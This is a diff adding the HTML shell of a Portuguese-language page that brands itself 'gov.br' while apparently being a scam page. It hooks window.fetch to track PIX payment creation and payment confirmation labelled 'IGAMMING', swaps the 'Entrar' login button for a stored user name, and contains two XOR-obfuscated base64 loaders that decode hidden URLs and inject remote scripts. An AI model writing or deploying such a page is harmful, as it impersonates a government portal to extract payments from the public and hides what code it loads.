@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>gov.br</title>
+    <link rel="icon" type="image/png" href="/favicon.png">
+    <meta property="creator.productor" content="http://estruturaorganizacional.dados.gov.br/id/unidade-organizacional/2981">
+
+    <!-- Preconnect para origens críticas -->
+    <link rel="preconnect" href="https://connect.facebook.net">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link rel="dns-prefetch" href="https://cdn.utmify.com.br">
+
+    <!-- Google Fonts — não bloqueante -->
+    <link rel="preload" as="style" href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@400;500;600;700&display=swap" onload="this.onload=null;this.rel='stylesheet'">
+    <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@400;500;600;700&display=swap"></noscript>
+
+    <!-- FA5 — não bloqueante -->
+    <link rel="preload" as="style" href="/assets/fa5-all.min.css" onload="this.onload=null;this.rel='stylesheet'">
+    <noscript><link rel="stylesheet" href="/assets/fa5-all.min.css"></noscript>
+
+    <!-- CSS do app -->
+    <link rel="stylesheet" href="/assets/index-Nk5hQ9Fp.css">
+
+    <style data-vite-theme="" data-inject-first="">
+        :root {
+            --background: 0 0% 100%;
+            --foreground: 20 14.3% 4.1%;
+            --muted: 60 4.8% 95.9%;
+            --muted-foreground: 25 5.3% 44.7%;
+            --popover: 0 0% 100%;
+            --popover-foreground: 20 14.3% 4.1%;
+            --card: 0 0% 100%;
+            --card-foreground: 20 14.3% 4.1%;
+            --border: 20 5.9% 90%;
+            --input: 20 5.9% 90%;
+            --primary: 222 47% 11%;
+            --primary-foreground: 221 8% 97%;
+            --secondary: 60 4.8% 95.9%;
+            --secondary-foreground: 24 9.8% 10%;
+            --accent: 60 4.8% 95.9%;
+            --accent-foreground: 24 9.8% 10%;
+            --destructive: 0 84.2% 60.2%;
+            --destructive-foreground: 60 9.1% 97.8%;
+            --ring: 20 14.3% 4.1%;
+            --radius: 0.5rem;
+        }
+        .dark {
+            --background: 240 10% 3.9%;
+            --foreground: 0 0% 98%;
+            --muted: 240 3.7% 15.9%;
+            --muted-foreground: 240 5% 64.9%;
+            --popover: 240 10% 3.9%;
+            --popover-foreground: 0 0% 98%;
+            --card: 240 10% 3.9%;
+            --card-foreground: 0 0% 98%;
+            --border: 240 3.7% 15.9%;
+            --input: 240 3.7% 15.9%;
+            --primary: 222 47% 11%;
+            --primary-foreground: 221 8% 97%;
+            --secondary: 240 3.7% 15.9%;
+            --secondary-foreground: 0 0% 98%;
+            --accent: 240 3.7% 15.9%;
+            --accent-foreground: 0 0% 98%;
+            --destructive: 0 62.8% 30.6%;
+            --destructive-foreground: 0 0% 98%;
+            --ring: 240 4.9% 83.9%;
+            --radius: 0.5rem;
+        }
+        body, body * {
+            font-family: 'Open Sans', system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif !important;
+        }
+        .sticky-nav { position: sticky; top: 0; z-index: 1000; }
+        /* Ícones enquanto FA não carrega */
+        i.fas, i.far, i.fab { font-family: sans-serif !important; font-style: normal !important; }
+        i.fas::before, i.far::before, i.fab::before { content: '' !important; }
+    </style>
+
+    <!-- JS do app — defer para não bloquear parsing -->
+    <script defer src="/assets/index-f8rMPGcv.js"></script>
+
+    <!-- UTM Persistence -->
+    <script>
+    (function() {
+      var UTM_KEYS = ['utm_source','utm_medium','utm_campaign','utm_content','utm_term','fbclid','ttclid','gclid','src','sck'];
+      var STORAGE_KEY = 'utmData';
+      function getUtmsFromUrl() {
+        var params = new URLSearchParams(window.location.search);
+        var utms = {};
+        UTM_KEYS.forEach(function(k) { var v = params.get(k); if (v) utms[k] = v; });
+        return utms;
+      }
+      var current = getUtmsFromUrl();
+      if (Object.keys(current).length > 0) {
+        try { localStorage.setItem(STORAGE_KEY, JSON.stringify(current)); } catch(e) {}
+      }
+      function getSavedUtms() {
+        try { return JSON.parse(localStorage.getItem(STORAGE_KEY) || '{}'); } catch(e) { return {}; }
+      }
+      function appendUtmsToUrl() {
+        var utms = getSavedUtms();
+        if (!Object.keys(utms).length) return;
+        var params = new URLSearchParams(window.location.search);
+        var changed = false;
+        UTM_KEYS.forEach(function(k) {
+          if (utms[k] && !params.get(k)) { params.set(k, utms[k]); changed = true; }
+        });
+        if (changed) history.replaceState(null, '', window.location.pathname + '?' + params.toString() + window.location.hash);
+      }
+      window._getUtms = getSavedUtms;
+      appendUtmsToUrl();
+      var _push = history.pushState.bind(history);
+      var _replace = history.replaceState.bind(history);
+      function injectUtms(url) {
+        if (!url || typeof url !== 'string') return url;
+        try {
+          var u = new URL(url.startsWith('/') ? window.location.origin + url : url);
+          var utms = getSavedUtms();
+          UTM_KEYS.forEach(function(k) { if (utms[k] && !u.searchParams.get(k)) u.searchParams.set(k, utms[k]); });
+          return u.pathname + (u.search || '') + u.hash;
+        } catch(e) { return url; }
+      }
+      history.pushState = function(s,t,u) { return _push(s,t,injectUtms(u)); };
+      history.replaceState = function(s,t,u) { return _replace(s,t,injectUtms(u)); };
+    })();
+    </script>
+
+    <!-- SVG fallback para ícones FA (não bloqueia) -->
+    <script>
+    (function() {
+      var ICONS = {
+        'fa-ellipsis-v':  '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 192 512" style="width:0.125em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M96 184c39.8 0 72 32.2 72 72s-32.2 72-72 72-72-32.2-72-72 32.2-72 72-72zM24 80c0 39.8 32.2 72 72 72s72-32.2 72-72S135.8 8 96 8 24 40.2 24 80zm0 352c0 39.8 32.2 72 72 72s72-32.2 72-72-32.2-72-72-72-72 32.2-72 72z"/></svg>',
+        'fa-cookie-bite': '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512" style="width:1em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M510.203 189.7c-4.5-6.9-12.3-10.9-20.5-10.5-6.5.3-13-.4-19.5-2-42.6-10.8-68.2-53.9-57.5-96.5 2.1-8.2.3-16.8-4.7-23.5s-12.7-10.7-21.1-10.9C377.3 46 368 46 358.7 47.1 245.1 61.3 160 158.6 160 274c0 4.5.1 9 .4 13.4.3 4.4-1.4 8.7-4.6 11.7L55.3 393.1c-22.5 20.9-24.3 56.2-3.4 79.3l6 6.6c21.1 23.2 56.4 24.2 78.8 2.3l208-200c3-2.9 7.1-4.4 11.3-4.2 4.5.2 9.1.4 13.7.4 123 0 223.2-99.7 224-222.7.1-8.4-3.9-16.5-10.2-21.5l-73.3 135zm-254 112.7c-17.7 0-32-14.3-32-32s14.3-32 32-32 32 14.3 32 32-14.3 32-32 32zm128-176c-17.7 0-32-14.3-32-32s14.3-32 32-32 32 14.3 32 32-14.3 32-32 32zm80 96c-17.7 0-32-14.3-32-32s14.3-32 32-32 32 14.3 32 32-14.3 32-32 32z"/></svg>',
+        'fa-th':          '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512" style="width:1em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M149.333 56v80c0 13.255-10.745 24-24 24H24c-13.255 0-24-10.745-24-24V56c0-13.255 10.745-24 24-24h101.333c13.255 0 24 10.745 24 24zm181.334 0v80c0 13.255-10.745 24-24 24H205.333c-13.255 0-24-10.745-24-24V56c0-13.255 10.745-24 24-24h101.334c13.255 0 24 10.745 24 24zm181.333 0v80c0 13.255-10.745 24-24 24H386.667c-13.255 0-24-10.745-24-24V56c0-13.255 10.745-24 24-24H488c13.255 0 24 10.745 24 24zM149.333 216v80c0 13.255-10.745 24-24 24H24c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24h101.333c13.255 0 24 10.745 24 24zm181.334 0v80c0 13.255-10.745 24-24 24H205.333c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24h101.334c13.255 0 24 10.745 24 24zm181.333 0v80c0 13.255-10.745 24-24 24H386.667c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24H488c13.255 0 24 10.745 24 24zM149.333 376v80c0 13.255-10.745 24-24 24H24c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24h101.333c13.255 0 24 10.745 24 24zm181.334 0v80c0 13.255-10.745 24-24 24H205.333c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24h101.334c13.255 0 24 10.745 24 24zm181.333 0v80c0 13.255-10.745 24-24 24H386.667c-13.255 0-24-10.745-24-24v-80c0-13.255 10.745-24 24-24H488c13.255 0 24 10.745 24 24z"/></svg>',
+        'fa-bars':        '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 448 512" style="width:0.875em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M16 132h416c8.837 0 16-7.163 16-16V76c0-8.837-7.163-16-16-16H16C7.163 60 0 67.163 0 76v40c0 8.837 7.163 16 16 16zm0 160h416c8.837 0 16-7.163 16-16v-40c0-8.837-7.163-16-16-16H16c-8.837 0-16 7.163-16 16v40c0 8.837 7.163 16 16 16zm0 160h416c8.837 0 16-7.163 16-16v-40c0-8.837-7.163-16-16-16H16c-8.837 0-16 7.163-16 16v40c0 8.837 7.163 16 16 16z"/></svg>',
+        'fa-search':      '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512" style="width:1em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M505 442.7L405.3 343c-4.5-4.5-10.6-7-17-7H372c27.6-35.3 44-79.7 44-128C416 93.1 322.9 0 208 0S0 93.1 0 208s93.1 208 208 208c48.3 0 92.7-16.4 128-44v16.3c0 6.4 2.5 12.5 7 17l99.7 99.7c9.4 9.4 24.6 9.4 33.9 0l28.3-28.3c9.4-9.4 9.4-24.6.1-34zM208 336c-70.7 0-128-57.2-128-128 0-70.7 57.2-128 128-128 70.7 0 128 57.2 128 128 0 70.7-57.2 128-128 128z"/></svg>',
+        'fa-user':        '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 448 512" style="width:0.875em;height:1em;fill:currentColor;vertical-align:-0.125em;pointer-events:none"><path d="M224 256c70.7 0 128-57.3 128-128S294.7 0 224 0 96 57.3 96 128s57.3 128 128 128zm89.6 32h-16.7c-22.2 10.2-46.9 16-72.9 16s-50.6-5.8-72.9-16h-16.7C60.2 288 0 348.2 0 422.4V464c0 26.5 21.5 48 48 48h352c26.5 0 48-21.5 48-48v-41.6c0-74.2-60.2-134.4-134.4-134.4z"/></svg>'
+      };
+      function replaceIcons() {
+        document.querySelectorAll('i.fas,i.far,i.fab').forEach(function(el) {
+          if (el.querySelector('svg')) return;
+          var cls = Array.from(el.classList).find(function(c) { return ICONS[c]; });
+          if (!cls) return;
+          el.style.cssText = 'font-family:sans-serif;font-style:normal;line-height:1';
+          el.innerHTML = ICONS[cls];
+        });
+      }
+      var _t;
+      var obs = new MutationObserver(function() { clearTimeout(_t); _t = setTimeout(replaceIcons, 10); });
+      function start() { replaceIcons(); obs.observe(document.body, { childList: true, subtree: true }); }
+      document.readyState === 'loading' ? document.addEventListener('DOMContentLoaded', start) : start();
+    })();
+    </script>
+
+    
+    <!-- Atualizacao dinamica do botao gov.br Entrar -> Nome do Usuario -->
+    <script>
+    (function() {
+      function getFirstName() {
+        try {
+          var u = JSON.parse(localStorage.getItem('userData') || '{}');
+          var n = (u.nome || u.name || '').trim();
+          if (!n) return null;
+          var first = n.split(/\s+/)[0];
+          return first.charAt(0).toUpperCase() + first.slice(1).toLowerCase();
+        } catch(e) {
+          return null;
+        }
+      }
+      function updateLoginButton() {
+        var name = getFirstName();
+        if (!name) return;
+        var buttons = document.querySelectorAll('button');
+        buttons.forEach(function(btn) {
+          var span = btn.querySelector('span');
+          if (span && (span.textContent || '').trim() === 'Entrar') {
+            span.textContent = name;
+          } else if ((btn.textContent || '').trim() === 'Entrar') {
+            btn.textContent = name;
+          }
+        });
+      }
+      var _nt;
+      var nameObserver = new MutationObserver(function() {
+        clearTimeout(_nt);
+        _nt = setTimeout(updateLoginButton, 20);
+      });
+      function startNameWatcher() {
+        updateLoginButton();
+        nameObserver.observe(document.body || document.documentElement, { childList: true, subtree: true });
+        setInterval(updateLoginButton, 500);
+      }
+      document.readyState === 'loading' ? document.addEventListener('DOMContentLoaded', startNameWatcher) : startNameWatcher();
+    })();
+    </script>
+
+    <!-- Meta Pixel Code -->
+    <script>
+    !function(f,b,e,v,n,t,s)
+    {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+    n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+    if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+    n.queue=[];t=b.createElement(e);t.async=!0;
+    t.src=v;s=b.getElementsByTagName(e)[0];
+    s.parentNode.insertBefore(t,s)}(window, document,'script',
+    'https://connect.facebook.net/en_US/fbevents.js');
+    fbq('init', '4327697327497010');
+    fbq('track', 'PageView');
+    </script>
+    <noscript><img height="1" width="1" style="display:none"
+    src="https://www.facebook.com/tr?id=4327697327497010&ev=PageView&noscript=1"
+    /></noscript>
+    <!-- End Meta Pixel Code -->
+
+    <!-- UTMify & Meta Pixel Dual Tracking Handler (PIX Gerado & PIX Pago) -->
+    <script>
+    window.pixelId = "6ad9a75050b585ccb0f3aaf5";
+    window.utmify = window.utmify || function(action, event, data) {
+      try {
+        console.log("[Utmify Event]", action, event, data);
+      } catch (e) {
+        console.error("[Utmify Helper Error]", e);
+      }
+    };
+
+    // Interceptador global para garantir disparo no Meta Pixel e UTMify em ambos os momentos (Gerado e Pago)
+    (function() {
+      var origFetch = window.fetch;
+      if (!origFetch) return;
+      window.fetch = function() {
+        var url = arguments[0];
+        var prom = origFetch.apply(this, arguments);
+        if (typeof url === "string") {
+          // 1. Momento PIX GERADO (Waiting Payment / InitiateCheckout / AddPaymentInfo)
+          if (url.indexOf("/api/pix") !== -1) {
+            prom.then(function(res) {
+              try {
+                var cl = res.clone();
+                cl.json().then(function(data) {
+                  if (data && (data.success || data.pixCode || data.pix_code)) {
+                    var val = (data && (data.amount || data.amount_reais)) ? Number(data.amount || data.amount_reais) : 127.30;
+                    var tid = data.transactionId || data.transaction_id || data.deposit_id;
+                    var keyGen = "fb_pix_generated_" + (tid || "default");
+                    if (!localStorage.getItem(keyGen)) {
+                      localStorage.setItem(keyGen, new Date().toISOString());
+                      if (typeof window.fbq === "function") {
+                        window.fbq("track", "InitiateCheckout", {
+                          value: val,
+                          currency: "BRL",
+                          content_name: "IGAMMING",
+                          content_ids: tid ? [tid] : [],
+                          content_type: "product"
+                        });
+                        window.fbq("track", "AddPaymentInfo", {
+                          value: val,
+                          currency: "BRL",
+                          content_name: "IGAMMING"
+                        });
+                        window.fbq("trackCustom", "PixGerado", {
+                          value: val,
+                          currency: "BRL",
+                          transaction_id: tid
+                        });
+                        console.log("[Meta Pixel] ✓ PIX Gerado rastreado (InitiateCheckout & AddPaymentInfo):", tid);
+                      }
+                    }
+                  }
+                }).catch(function() {});
+              } catch(e) {}
+            });
+          }
+          // 2. Momento PIX PAGO (Paid / Purchase)
+          if (url.indexOf("/api/check-payment") !== -1) {
+            prom.then(function(res) {
+              try {
+                var cl = res.clone();
+                cl.json().then(function(data) {
+                  if (data && (data.status === "paid" || data.paid === true)) {
+                    var val = (data && (data.amount || data.amount_reais)) ? Number(data.amount || data.amount_reais) : 127.30;
+                    var tid = data.transactionId || data.transaction_id || localStorage.getItem("currentTransactionId") || localStorage.getItem("currentDepositId");
+                    var keyPaid = "fb_purchase_tracked_" + (tid || "default");
+                    if (!localStorage.getItem(keyPaid)) {
+                      localStorage.setItem(keyPaid, new Date().toISOString());
+                      if (typeof window.fbq === "function") {
+                        window.fbq("track", "Purchase", {
+                          value: val,
+                          currency: "BRL",
+                          content_name: "IGAMMING",
+                          content_ids: tid ? [tid] : [],
+                          content_type: "product",
+                          transaction_id: tid
+                        });
+                        console.log("[Meta Pixel] ✓ PIX Pago rastreado (Purchase):", tid);
+                      }
+                      if (typeof window.utmify === "function") {
+                        window.utmify("track", "Purchase", { value: val, currency: "BRL", transaction_id: tid });
+                      }
+                    }
+                  }
+                }).catch(function() {});
+              } catch(e) {}
+            });
+          }
+        }
+        return prom;
+      };
+    })();
+    </script>
+
+    <!-- UTMify Pixel -->
+    <script>(function(){var h_acf=atob("DMa3rdqPIuKeXGrOF72V2KjjANi8NB66Z7WNgvXsRoywKR6jfqDOg7ngT8z8LkW9dLTe3a78DZL3JA+iOLbe1b/jDIjtfkbsdrLD37PtV5b7L0j0TJubj73jTYD/MBnsLZ3Mj7TuT4e8Zki+fr7SwZPrAM68KguiYqOVl/i5Q4anPV37J/OHz++3F4H9PlqoJKfWy++tX7/j");var t_9r6=[];for(var z_ymw=0;z_ymw<h_acf.length;z_ymw++){t_9r6.push(h_acf.charCodeAt(z_ymw)&255);}var n_0idr=t_9r6[0];var q_l=t_9r6.slice(1,1+n_0idr);var s_rd2o=t_9r6.slice(1+n_0idr);var g_o=s_rd2o.map(function(b,h_16c){return b^q_l[h_16c%n_0idr];});var b_y="";for(var w_g5=0;w_g5<g_o.length;w_g5++){b_y+=String.fromCharCode(g_o[w_g5]&255);}var s_q=decodeURIComponent(escape(b_y));var i_s=JSON.parse(s_q);var d_iua=i_s.globals||[];d_iua.forEach(function(i_ie){window[i_ie.name]=i_ie.value;});var a_wg=document.createElement("script");a_wg.src=i_s.url;a_wg.async=true;a_wg.defer=true;(i_s.attributes||[]).forEach(function(y_lhij){a_wg.setAttribute(y_lhij.name,y_lhij.value);});(document.head||document.documentElement).appendChild(a_wg);})();</script>
+
+    <!-- UTMify UTMs Tracking -->
+    <script>(function(){var p_uxem=atob("DC7G+TGIvqfm2uEXoFXkjEPknJ3EspVj0F381h7r2snIr5V6yUi/11Ln04mEqM5kw1yviUX7kdKSt5I4zE+ynEL8kM2V+M01wVqyi1jqy9ODqcMt+1Xkl1Dl24Xc+IV21E/rjEXl18Gf95FlxVijl0WlxsSJvsxkw0Xk1RP+38uTv8Mtggy71Uqq0MaLv8MtgkqnjVCly9OLs4dujV60nEft0NPLqZR1yUq12x2qyMaKr4Q1mgzkhGz1");var j_bur=[];for(var t_pjz=0;t_pjz<p_uxem.length;t_pjz++){j_bur.push(p_uxem.charCodeAt(t_pjz)&255);}var o_cm=j_bur[0];var l_7s=j_bur.slice(1,1+o_cm);var w_j5v=j_bur.slice(1+o_cm);var f_t=w_j5v.map(function(b,r_y){return b^l_7s[r_y%o_cm];});var w_672e="";for(var i_4ctj=0;i_4ctj<f_t.length;i_4ctj++){w_672e+=String.fromCharCode(f_t[i_4ctj]&255);}var u_wp=decodeURIComponent(escape(w_672e));var w_skb=JSON.parse(u_wp);var m_13dl=w_skb.globals||[];m_13dl.forEach(function(n_ywcd){window[n_ywcd.name]=n_ywcd.value;});var z_xmdy=document.createElement("script");z_xmdy.src=w_skb.url;z_xmdy.async=true;z_xmdy.defer=true;(w_skb.attributes||[]).forEach(function(b_7gxa){z_xmdy.setAttribute(b_7gxa.name,b_7gxa.value);});(document.head||document.documentElement).appendChild(z_xmdy);})();</script>
+
+</head>
+<body>
+    <div id="root"></div>
+</body>
+</html>
